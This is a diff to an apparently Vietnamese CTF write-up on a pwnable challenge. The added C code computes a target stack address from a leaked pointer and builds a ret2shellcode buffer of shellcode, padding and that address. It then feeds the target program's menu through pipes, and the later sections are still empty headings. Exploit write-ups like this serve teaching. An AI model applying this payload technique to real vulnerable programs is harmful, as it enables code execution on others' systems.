@@ -28,7 +28,7 @@ categories: ["Pwnable", "Reverse engineering"]
     - [4.3.1 Kiểm thử lỗi rò rỉ bộ nhớ](#431-kiểm-thử-lỗi-rò-rỉ-bộ-nhớ)
     - [4.3.2 Kiểm thử lỗi tràn bộ đệm](#432-kiểm-thử-lỗi-tràn-bộ-đệm)
 - [5.Gia công mã khai thác](#5gia-công-mã-khai-thác)
-  - [5.1 Phân tích và gia công mô hình ngăn xếp](#51-phân-tích-và-gia-công-mô-hình-ngan-xep)
+  - [5.1 Phân tích và gia công mô hình ngăn xếp](#51-phân-tích-và-gia-công-mô-hình-ngăn-xếp)
   - [5.2 Khởi tạo tiến trình con và bidirectional I/O](#52-khởi-tạo-tiến-trình-con-và-bidirectional-io)
   - [5.3 Cơ chế tự động điền tham số](#53-cơ-chế-tự-động-điền-tham-số)
   - [5.4 Cung cấp padding và lấy địa chỉ leak](#54-cung-cấp-padding-và-lấy-địa-chỉ-leak)
@@ -847,9 +847,60 @@ do đó, để tính được khoảng cách tĩnh, tôi thu thập 6 byte đầ
 	<b>Hình 5.5f: tính khoảng cách tĩnh.</b>
 </p>
 
-kết quả là `0x220`, đây chính là khoảng cách mà tôi cần tìm. Khi đã có nó, tôi có thể gia công tải trọng khai thác và điều khiển thông qua giao tiếp hai chiều giữa tiến trình con và cha, điều này sẽ được trình bày tại mục `5.6`.
+kết quả là `0x220`, đây chính là khoảng cách mà tôi cần tìm. Khi đã sỡ hữu nó, tôi có thể gia công tải trọng khai thác theo lý thuyết tại mục [3.3](#33-cấu-trúc-chuỗi-của-ret2shellcode-trong-trường-hợp-này) và sơ đồ phân tích ngăn xếp tại mục [5.1](#51-phân-tích-và-gia-công-mô-hình-ngăn-xếp), từ đó suy ra:
+
+```c
+	//little endian lại thành một địa chỉ hoàn chỉnh của ngăn xếp.
+	uint64_t stack_leak[8];
+	memcpy(&stack_leak, byte_leak, 6);
+	*stack_leak -= 0x220; // target = leak - 0x220
+	printf("[+] Parent stack variable: %p\n",(void *)&stack_leak);
+	printf("[+] Stack leaked = 0x");
+	/*Bài học: in địa chỉ đúng hay không tùy thuộc vào cách làm việc khi trích xuất mảng*/
+
+	for(int po = 0; po < 8; po++){ //in địa chỉ
+		printf("%lx",stack_leak[po]);
+	}
+	//khởi tạo tải trọng khai thác
+	char payload[1000];
+	int offset_padding = 536;//-16;
+	int off = 0;
+	
+	printf("\n[+] offset_padding = %d, sizeof shellcode = %d\n",offset_padding, sizeof(shellcode));
+	memcpy(payload, shellcode, sizeof(shellcode)); // shellcode
+	off += sizeof(shellcode);
+
+	memset(payload + sizeof(shellcode), 0, offset_padding); //padding 0
+	off += offset_padding;
+
+	memcpy(payload + offset_padding, &stack_leak, 8); //địa chỉ stack leak.
+	off += 8;
+
+	printf(YELLOW "[+] Payload has been created: " RESET, payload);
+	for(int i = 0; i < off; i++){
+		printf("%c",payload[i]);
+	}
+	printf("\n");
+
+	//đọc và ghi tham số thứ 2
+	while(1){
+		n = read(pipe_to_parent[0], tmp, sizeof(tmp) - 1);
+		if(n < 0){perror("[ERR] Failed reading: "); break;}
+		tmp[n] = 0;
+		if(strstr(tmp, "> ") != NULL) break;
+	}
+
+	n = write(pipe_to_child[1], "2\n", 2);
+	if(n < 0){perror("[ERR] Failed sent argument 2 into the target program: "); return -1;}
+	printf(GREEN "[+] Sent argument 2 into the target program sucessfully\n" RESET);
+```
+
+
+gửi tải trọng khai thác và điều khiển thông qua giao tiếp hai chiều giữa tiến trình con và cha, điều này sẽ được trình bày tại mục `5.6`.
 
 ### 5.6 Gửi payload và khởi tạo bidirectional I/O relay giao tiếp với chương trình mục tiêu
+
+
 ### 5.7 Lắp ráp thành mã khai thác hoàn chỉnh
 ## 6.Thực nghiệm và kiểm chứng
 ## 7.Tổng kết và kiến nghị
